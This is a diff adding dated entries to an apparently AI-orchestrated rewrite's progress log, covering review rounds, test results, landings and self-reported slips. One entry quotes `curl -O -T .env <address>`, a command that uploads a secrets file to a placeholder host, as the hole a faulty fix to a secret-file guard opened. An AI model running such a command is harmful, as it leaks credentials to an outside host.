@@ -2795,3 +2795,161 @@ The state of each piece is in `rewrite/STATE.md`; this is the order in which thi
 - `artifacts-rule` does not wait for it: it is green on its set on the landed tree and beside `status`, and
   the story run from its tree passed. It is replayed onto the tip and takes a full check by itself.
 
+### 2026-11-29 01:00: the conflict of `verdicts-rest` with `status` is resolved and confirmed; its replay is finished
+
+- 00:46: the full check of `artifacts-rule` alone started (`664b1d83` on `4f20a9b6`;
+  `U/.check/stack-13/full.txt`). No record commit until it ends.
+- `widen-verdicts-rest-r4` (one pass, nothing open): `state/steps.py` holds `status`'s refusal text for a run
+  that is not live and no `walled_not_built` refusal; the pairwise diffs show each unit's change and nothing
+  else; putting either old side back fails a test (one test of `status`, eleven of `verdicts-rest`).
+  `unit.sh continue verdicts-rest`: `53a34615` on `status`'s earlier commit `72af8613`, `scope` clean.
+- Its set on that stack: 953 passed, 1 failed: the cross test with the silent first session start, which the
+  round recorded as its own finding id (`STACK-verdicts-rest-r4-3`); it is `STACK-status-1`, and the owner
+  record of `verdicts-rest` says so. The confirmation measured where it comes from: it fails at the level of
+  `status` and passes one level below.
+
+### 2026-11-29 01:05 to 01:17 — `spike-bounds` and a spec round launched; `wave-checks` closed and stacked; `agents-product` into a third round
+
+- **`spike-bounds` is cut and its build launched** (01:05; `wfcl6nghb`, `wf_4583cdd8-ae0`), from the tip
+  `4f20a9b6`. Its set runs from the build on and holds the whole hooks suite but the latency test (it changes
+  `hooks/registry.py` and `hooks/paths.py`), the tests of `registers-spikes`, the schema fixtures, the policy
+  test, `test_e2e_probe.py`, the story-path tests, the cross tests and the lint suite. Four hunk lines its
+  notes promise were added to `wave-2/paths.txt` at the cut (`hooks/reads.py`, two test files of
+  `registers-spikes`, `tests/hooks/test_ordinary_commands.py`). Its notes are in the launch file in the main
+  checkout; the call gave four corrections (no whole suite; the added hunks, with the smallest change to
+  `search_root`, which `fix-walls-glob` is changing; the rule is on the path of the real run; three lessons of
+  the stack).
+- **`wave-checks` reported at 01:05** (review: 16 findings, a blocker among them; two fix passes: 11 of 16
+  confirmed, then 5 of 7). Three stand, none on the path of ordinary use: a cross test that cannot tell the
+  kind rule from the method rule, the repro lines of a project path with a space, two failure lines at a very
+  long project root. One hunk sanctioned (`tests/unit/test_gate_wave_cli.py`: the landed test pinned "not
+  built yet" for the three rows the unit builds). Owners: the round `fix-wave-checks` on the trunk after its
+  landing (four findings, path lines written), `gate-sweep`, `jobs-rest`, close-out; two builder tickets were
+  closed by the unit's own fixes. Sealed, replayed onto `artifacts-rule` without conflict (`f6e5dada`), `scope`
+  clean; its set on the stack started at 01:10 (`U/.orch/stack_set.sh`, a new helper for that step).
+- **The third spec round is launched** (01:12; `ws5jwd0yc`, `wf_8bc67f07-b6d`) with eleven wordings, not
+  twelve: `widen-spec-round-2-C2-2` is held, because its file `tables/rules.toml` is changed by
+  `artifacts-rule` (in its full check) and `rules-secrets`, and an uncommitted edit of it in the main checkout
+  would stop the landing's fast-forward. The call's findings point at the launch file for their texts.
+- **`agents-product` reported at 01:10** (review: 12 findings, three majors; two fix passes: 9 of 12, then 4
+  of 5) with one major on the path of ordinary use: `intake` and `requirements` cite a template and state no
+  place, no command gives the place, and an agent that guesses writes a file the hooks let through and
+  `vsdd validate` refuses. Sealed, replayed onto `wave-checks` without conflict (`6562de8d`), `scope` clean,
+  and **a third round launched** (01:15; `wknooxqwj`, `wf_0ebd79a3-c86`): the places a method must state are
+  derived from the artifact registry, with one differential test per method. Ten tickets of its builder and
+  first fixer have owners: four wordings to the next spec round, two findings about `gate-guard`'s fix line
+  and the corpus to a round `fix-gate-guard` on the trunk (path lines written), `agents-architect`,
+  `wf-spike-discover`, `lint-close`, close-out.
+- Corrections of times this session gave before it read them: `spike-bounds` was launched at 01:05 and the
+  spec round at 01:12 (the run folders' creation times).
+- **`agents-reviewers` and `agents-architect` are cut and their builds launched** (01:19; `wdsa4js38`,
+  `wf_61a0d185-993`; `w227euvi3`, `wf_ff0d16e1-4ed`), both from the top of the stack (`6562de8d`), since
+  `agents-product` is on it. Each knows that `agents-product` is in a round on the sentences about a
+  fixed-name file's place, and takes such a place from the artifact registry.
+- **`flags-core` is cut and its build launched** (01:25; `wayyzbyzz`, `wf_22c1764a-5d7`), from the closed top
+  of the stack (`f6e5dada`: `artifacts-rule`, which its row needs, and `wave-checks`), without waiting for
+  the full check of `artifacts-rule` to end. Its set holds the whole hooks suite, because it changes the
+  three policy tables.
+- The rows of the rounds `fix-artifacts-rule`, `fix-status` and `fix-wave-checks` are written in
+  `U/.orch/fix_round.py` with their path lines (01:23); `land_record.py` knows the four new round names.
+
+### 2026-11-29 01:31 — `baseline`'s third round closed with nothing open; the unit is on the stack
+
+- The round settled each of the four cross tests by measurement, and each was the test's side: the driving of
+  a job command (`wait=0`, the pending object), the report's path inside the worktree, an ingest asked of a
+  project whose specification is already approved, and an import record written past the importer's own
+  path. Every corrected test fails on its break. The dead line of `gate_ingest.py` is gone and the design
+  file of the baseline schema holds the shipped content. Confirmed 4 of 4; the set 1,108 passed.
+- One minor about the wave gate's own code came out of the confirmation (`widen-baseline-r3-C1-1`: at a base
+  that wrote no report the wave gate judges against an empty reference where the green gate judges against
+  none; it errs on the strict side). Owner: the round `fix-wave-checks`, whose row and path lines are extended.
+- Learned from the round: the design files of shipped schemas are pointers to the shipped files, and no
+  check compares their content (`build.py` reads nothing under `rewrite/`). The guidance of the spec round
+  said otherwise; the script's sentence is corrected for the next round.
+- Sealed (`fix(next): baseline round three`), replayed onto `wave-checks` without conflict (`b8c20440`),
+  `scope` clean. Its set on the stack of three and the story run from its worktree started at 01:33.
+
+### 2026-11-29 01:37 — `wave-checks` is red on the stack in one cross test; its third round
+
+- Its set on the stack (01:10 to 01:35, one process): build check clean, static passed, node 132 of 132,
+  794 passed, 12 skipped, 2 expected failures, **1 failed**:
+  `tests/cross/test_wave_checks__gate_plan.py::test_derive_joins_the_maps_critical_modules`. The unit's own
+  runs could not see it: its base did not hold `gate-plan`, which landed at 00:13.
+- Read on both sides before the round: the reader `gates/checks/modules.py` takes the map's place from the
+  artifact registry (`.factory/specs/architecture/modules.toml`); the test, written by `gate-plan` before the
+  reader existed, writes `.factory/modules.toml`. The test's setup is the wrong side. In the same file the
+  unreadable-map reason is asserted only through a stand-in, and the test of the absent reader skips once the
+  reader is stacked, so nothing measures that path any more.
+- `STACK-wave-checks-1` is recorded; the round `widen-wave-checks-r3` is launched (01:37; `w1q1vqq56`,
+  `wf_a9b5033f-fe1`) on that one file, with a small set (the cross tests, the route tests, the reader's tests,
+  the story-path tests, the lint suite).
+- It is the fifth cross test of five, written before its provider existed, that was wrong at the first
+  meeting; and the second time today that a typed place of an artifact differed from the registry's (the
+  other is `agents-product`'s open finding).
+- **The story run from `baseline`'s worktree on the stack passed at 01:37** (13 of 13 checks, 225 s, one
+  attempt; `results/widen-baseline-stack-story.json`): the red and green gates with the comparison ran in a
+  real story on a tree that holds `artifacts-rule` and `wave-checks` below it.
+
+### 2026-11-29 01:40 — wave 3 begins: `skills-tools` is cut; a mistake with the wave's argument tool, put right
+
+- **`skills-tools` (K3b) is cut from the tip and its build launched** (01:40; `wmcuk2xdl`, `wf_40744dd4-124`):
+  the first unit of wave 3. Its row needs `agents-analysis`, `observe`, `export` and `lint`, all landed.
+  No other unit of wave 3 can be cut yet.
+- **A mistake of the orchestrating session.** The resume record still said that a launch-argument tool for
+  wave 3 was owed. It was not: `rewrite/tools/make_unit_args_w3.py` has been committed since 06:26 on
+  2026-11-28. Without looking at the path first, the session wrote a new file over it between 01:38 and 01:40 and generated
+  the launch file of `skills-tools` with that. Noticed from `git status` (the file showed as modified,
+  not as new); the committed tool was put back with `git checkout HEAD --` of that one path at 01:41 (the
+  rewrite is kept in the session's scratchpad). Compared: for `skills-tools` the two give the same fields and
+  the same lines of the notes word for word, in another order and with other labels ((a) to (g) against [E1]
+  to [E7]); the launch file is left as the build was given it. The stale sentence of the record is corrected.
+  The rule it broke: look at a path before writing to it.
+
+### 2026-11-29 01:58 to 02:04 — three reports: `rules-secrets` into a fourth round with a change of approach; the spec round done; `fix-lint` closed, and a fault in how test sets were written
+
+- **`rules-secrets`' third round ended at 01:58** after two passes with two majors. The first pass rebuilt the
+  reader of curl's and wget's options by the programs' grammar; its confirmation found that the rebuild had
+  dropped the reading of a bare '@' word; the second pass put that back and, in doing so, entered `-O` as an
+  option that takes a value, so that `curl -O -T .env <address>` passes, which every earlier mark refused. It is
+  the fourth time a correction of that reader opened a hole. The other major is a wrong letter in wget's table
+  (a false refusal). Sealed and replayed onto `artifacts-rule` (`e1f42bb9`; the registry file resolved by the
+  tool).
+- **A fourth round is launched** (02:02; `wje4rytf7`, `wf_966c29c9-9d4`) **with a change of approach that the
+  orchestrating session set**: the rule is closed toward refusal by a net that does not depend on the option
+  tables. Every word of a curl or wget command that names a secret file is refused unless the grammar reading
+  places it at one of a few named safe positions (the value of an option that only writes, literal text, an
+  address with a network scheme); the grammar reader stays, for the exemptions and the reason, and can no
+  longer make a file word disappear. Tests take their options from the recorded help text of the two programs,
+  and a mutation test moves each letter between the valued and the flag tables and expects every refusal to
+  hold. The cost is accepted and recorded: a harmless command that names a secret file at an unlisted position
+  is refused.
+- **The third spec round ended at 01:59**: nine of eleven wordings made, two left for a builder (the other half
+  of each is a file a spec round may not write), confirmed in one pass, the trunk's checks green throughout.
+  It corrected its own assignment once: the derivation of `ci_required` from a delivered CI chore is built
+  (`delivery/checks.py`), so the page says what is built. Generators run; its files wait for the record commit.
+- **`fix-lint` ended at 02:00** after two passes: the six findings it was given are fixed and confirmed (the
+  cache-folder check now measures the temporary root the run's tests really use; the absent git of the tag
+  listing has its test; two small ones). One new finding goes to `lint-close`. Sealed, replayed onto
+  `artifacts-rule` (`8ed9631a`), `scope` clean; its set on the stack started at 02:04.
+- **A fault of the orchestrating session's tool, found by that round's confirmer** (`fix-lint-C1-2`): the set
+  given to the round named the folder `tests/hooks` together with two files inside it, and pytest 8.4.2 then
+  collects only the files (measured: 16 tests against 985). The round's fixers therefore ran 20 hooks tests
+  where the line promised the suite; the confirmer noticed the count and ran the suite by itself (983 passed).
+  `fix_round.py` now refuses such a line; four of its rows had the shape, of which only `fix-lint`'s had been
+  launched; a scan of every launch file found no other. Recorded as a lesson.
+
+### 2026-11-29 02:16 — `artifacts-rule` landed: thirty-nine levels on the trunk
+
+- The full check of its commit `664b1d83` on the tip `4f20a9b6` ran from 00:46 to 02:15 and was green: build
+  check clean, static passed, node green, spec lint clean, pytest 3,940 passed, 16 skipped, 3 expected
+  failures, no failure and no load failure, in 86 minutes. The story run from its tree had passed at 23:12 on
+  2026-11-28. Landed by fast-forward at 02:16.
+- The record: its five outcome files and the owner record ordered, the triage moved; the ledger has its 30
+  findings as 18 fixed and 12 with an owner (six of them the round `fix-artifacts-rule`), none open; `LANDED`
+  extended; the generators run (no brief changed; `next.yml` up to date); the main checkout's build check and
+  static check green. Ledger: 2,182 findings: 1,805 fixed, 316 with an owner, 38 open, 21 rejected, 2 not fixed.
+- With the same record commit: the third spec round's eleven spec files and its records; the results, owner
+  records, launch files, path lines and launch-note lines of everything since 00:45 (the entries above).
+- `baseline`'s set on the stack of three ended at 02:13: 1,155 passed, 9 skipped, 1 expected failure, 1 failed,
+  the cross test that `wave-checks`' third round is correcting; nothing of `baseline`'s own.
+
